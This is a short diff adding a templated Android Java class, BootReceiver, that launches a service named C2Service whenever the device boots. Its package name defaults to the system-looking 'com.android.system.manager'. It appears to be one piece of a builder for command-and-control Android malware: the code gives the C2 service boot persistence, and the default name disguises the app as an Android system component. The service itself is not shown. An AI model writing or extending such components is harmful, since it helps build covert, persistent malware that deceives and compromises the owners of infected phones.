@@ -1,0 +1,15 @@
+package {{ config.android.package | default('com.android.system.manager') }};
+
+import android.content.*;
+import android.os.Build;
+
+public class BootReceiver extends BroadcastReceiver {
+    @Override
+    public void onReceive(Context ctx, Intent intent) {
+        Intent svc = new Intent(ctx, C2Service.class);
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O)
+            ctx.startForegroundService(svc);
+        else
+            ctx.startService(svc);
+    }
+}
